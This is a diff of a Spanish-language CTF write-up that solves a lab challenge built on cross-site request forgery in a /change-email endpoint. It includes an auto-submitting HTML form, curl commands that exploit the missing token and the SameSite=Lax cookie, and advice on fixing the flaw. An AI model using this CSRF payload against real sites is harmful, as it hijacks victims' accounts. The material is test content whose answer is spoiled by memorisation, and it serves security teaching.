@@ -1,16 +1,49 @@
 # Solución: CSRF - Cambio de estado sin token
 
-## Objetivo
-Obtener la flag almacenada en `/flag.txt` explotando una vulnerabilidad CSRF en el endpoint `/change-email`.
-
-## Análisis de la aplicación
-1. Accede a la aplicación web (normalmente en `http://<IP>`). La aplicación te redirige a `/account`, donde se muestra un panel de cuenta del usuario "victima" con su email actual (`victima@example.com`).
-2. Observa el formulario para cambiar el email. No contiene ningún campo oculto tipo token anti-CSRF, solo el campo `email`.
-3. Inspecciona las cabeceras de las peticiones (p. ej., con las herramientas de desarrollador del navegador). Verás que la cookie de sesión se envía automáticamente en cada petición al mismo origen, pero no hay verificación del origen de la petición.
-
 ## Vulnerabilidad
-El endpoint `/change-email` (métodos GET y POST) procesa el parámetro `email` y actualiza la sesión sin comprobar si la petición proviene de un formulario legítimo de la propia aplicación. Esto permite a un atacante forjar una petición desde otro sitio que, al ser enviada por la víctima autenticada, se ejecuta con su sesión.
 
-## Explotación paso a paso
-1. **Asegúrate de tener una sesión activa** visitando `http://<IP>/account`. La aplicación crea automáticamente una sesión de "victima" si no existe.
-2. **Crea una página HTML maliciosa** (p. ej., `csrf.html`) que auto-envíe un formulario GET al endpoint vulnerable. Ejemplo:
+Cross-site request forgery (CWE-352). El endpoint `/change-email` acepta `GET` y `POST` (`app.all`),
+cambia el email de la sesión sin ningún token anti-CSRF y sin comprobar el origen de la petición. La
+cookie de sesión es `SameSite=Lax`, que el navegador sí envía en una navegación de nivel superior con
+`GET` desde otro sitio: una página del atacante puede cambiar el email de la víctima. Si el email nuevo
+es `flag@ctf.local`, la aplicación responde con la flag.
+
+## Herramientas
+
+Navegador y un editor de texto; `curl` para comprobarlo.
+
+## Pasos
+
+1. Visita `http://<IP>/account`: la aplicación crea una sesión de la usuaria "victima" y muestra su
+   email (`victima@example.com`). El formulario para cambiarlo no tiene ningún campo token oculto.
+2. Crea una página maliciosa, `csrf.html`, que mande el navegador de la víctima al endpoint vulnerable
+   con un `GET`:
+
+   ```html
+   <!doctype html>
+   <html><body>
+     <form id="f" action="http://<IP>/change-email" method="GET">
+       <input type="hidden" name="email" value="flag@ctf.local">
+     </form>
+     <script>document.getElementById('f').submit();</script>
+   </body></html>
+   ```
+
+3. Ábrela en el mismo navegador donde tienes la sesión: el formulario se envía solo, con tu cookie, y la
+   respuesta dice "¡Felicidades! Flag: ...".
+4. Lo mismo con `curl`, reutilizando la cookie de la sesión:
+
+   ```bash
+   curl -c c.txt http://<IP>/account > /dev/null
+   curl -b c.txt 'http://<IP>/change-email?email=flag@ctf.local'
+   ```
+
+## La flag
+
+Cambia en cada instancia: tiene la forma `CTF{..._<16 caracteres hexadecimales>}`.
+
+## Cómo se corrige
+
+Aceptar cambios de estado solo por `POST`, exigir un token anti-CSRF ligado a la sesión (por ejemplo
+`csurf` o el patrón de doble cookie), comprobar las cabeceras `Origin`/`Referer` y usar
+`SameSite=Strict` en la cookie de sesión.
